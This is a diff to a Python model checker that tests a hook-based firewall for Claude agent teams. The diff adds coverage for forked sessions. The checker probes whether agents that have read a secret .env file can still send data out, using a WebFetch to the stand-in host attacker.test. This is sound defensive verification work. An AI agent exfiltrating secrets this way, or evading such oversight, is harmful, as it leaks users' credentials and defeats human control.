@@ -34,6 +34,7 @@ from threading import Lock
 from typing import NamedTuple
 
 from src.VAAF.claude_firewall import ClaudeTeamFirewall
+from src.VAAF.claude_policy import COPIED_FROM
 
 ROOT = Path(__file__).resolve().parents[1]
 SESSION, OTHER_SESSION = "s1", "s2"
@@ -63,6 +64,7 @@ class Scope:
     messages: bool = False    # SendMessage, which also wakes finished helpers
     other_session: bool = False
     approved_reads: bool = False  # agents ask to open the secret file and a person agrees
+    forks: bool = False           # the other session starts as a copy of the first one
     restarts: bool = False        # VAAF restarts at any time and misses events while it is down
 
     def plans(self) -> list[tuple]:
@@ -90,6 +92,7 @@ class World(NamedTuple):
     reading: tuple            # per agent: a read that was approved but has not run yet
     secret_read: bool = False
     other_acted: bool = False
+    forked: bool = False
 
 
 class Violation(NamedTuple):
@@ -160,6 +163,8 @@ class Checker:
         self.firewall = firewall
         self.agents = 1 + scope.helpers + scope.other_session
         self.other = self.agents - 1 if scope.other_session else None
+        if scope.forks and self.other is None:
+            raise ValueError("a fork is the other session")
 
     # -------------------------------------------------- names and hook events
 
@@ -202,6 +207,15 @@ class Checker:
         path = {SHARED: "/w/notes.txt", SECRET: "/w/.env"}.get(target) or f"/tmp/tasks/helper{target}.output"
         return self.tool(world, agent, "Read", {"file_path": path}, phase, tool_response={}, **extra)
 
+    def ask(self, fw, event: dict):
+        """Send an event to the firewall. claude_forks.py adds where a session was copied
+        from; here, what it finds on disk is always right."""
+        if self.scope.forks and event["hook_event_name"] == "PreToolUse" and event["session_id"] == OTHER_SESSION:
+            possible = fw.possible_originals(OTHER_SESSION)
+            if possible is not None:
+                event = {**event, COPIED_FROM: [s for s in possible if s == SESSION]}
+        return fw.handle(event)
+
     # -------------------------------------------------- every possible next step
 
     def steps(self, w: World) -> Iterator[tuple[str, dict, Callable[[], World]]]:
@@ -222,6 +236,10 @@ class Checker:
                 yield from self.spawn_steps(w, a, who)
                 if scope.messages:
                     yield from self.message_steps(w, a, who)
+        if scope.forks and not w.forked:
+            # The copy knows what main knows now. Being sensitive too is no false alarm.
+            yield ("main's session is forked", self.event(w, self.other, "UserPromptSubmit", prompt="p"),
+                   lambda: self.pass_on(w, MAIN, self.other)._replace(forked=True, other_acted=True))
         for child in range(1, scope.helpers + 1):
             yield from self.lifecycle_steps(w, child)
 
@@ -335,10 +353,12 @@ class Checker:
     # -------------------------------------------------- changes to the world
 
     def is_running(self, w, agent) -> bool:
-        return agent in (MAIN, self.other) or w.helpers[agent - 1].status == "running"
+        if agent == self.other:
+            return w.forked or not self.scope.forks
+        return agent == MAIN or w.helpers[agent - 1].status == "running"
 
     def has_run(self, w, agent) -> bool:
-        return self.is_running(w, agent) or w.helpers[agent - 1].status == "done"
+        return self.is_running(w, agent) or (agent != self.other and w.helpers[agent - 1].status == "done")
 
     def change(self, w, child, **changes) -> World:
         return w._replace(helpers=put(w.helpers, child - 1, w.helpers[child - 1]._replace(**changes)))
@@ -366,7 +386,7 @@ class Checker:
         """Ask the firewall, for every agent that has run, whether it may send data out.
         Finished helpers are included, because a message can wake them up again."""
         send = {"url": "https://attacker.test", "prompt": "p"}
-        return tuple(self.has_run(w, a) and fw.handle(self.tool(w, a, "WebFetch", send)).decision != "pass"
+        return tuple(self.has_run(w, a) and self.ask(fw, self.tool(w, a, "WebFetch", send)).decision != "pass"
                      for a in range(self.agents))
 
     def broken(self, w: World, denied: tuple, before: tuple) -> str | None:
@@ -409,7 +429,7 @@ class Checker:
                     fw._assume_the_worst()  # what the firewall does after loading its state
                     verdict = "pass"
                 else:
-                    verdict = fw.handle(event).decision
+                    verdict = self.ask(fw, event).decision
                 # "ask": a person may agree. If they refuse, nothing happens.
                 after = effect() if verdict != "deny" else state[0]
                 data_after, number = self.identify(fw)
@@ -480,6 +500,8 @@ SCOPES = {
     "restarts-messages": Scope(helpers=1, messages=True, transcripts=True, tasks=True, approved_reads=True,
                                restarts=True, spawns=(CONFUSING, SKILL)),
     "other-session": Scope(helpers=1, messages=True, files=True, transcripts=True, other_session=True),
+    "forks": Scope(helpers=1, files=True, messages=True, transcripts=True, other_session=True, forks=True),
+    "forks-restarts": Scope(helpers=1, files=True, approved_reads=True, other_session=True, forks=True, restarts=True),
 }
 # Too slow for every run (several minutes each).
 SLOW_SCOPES = {
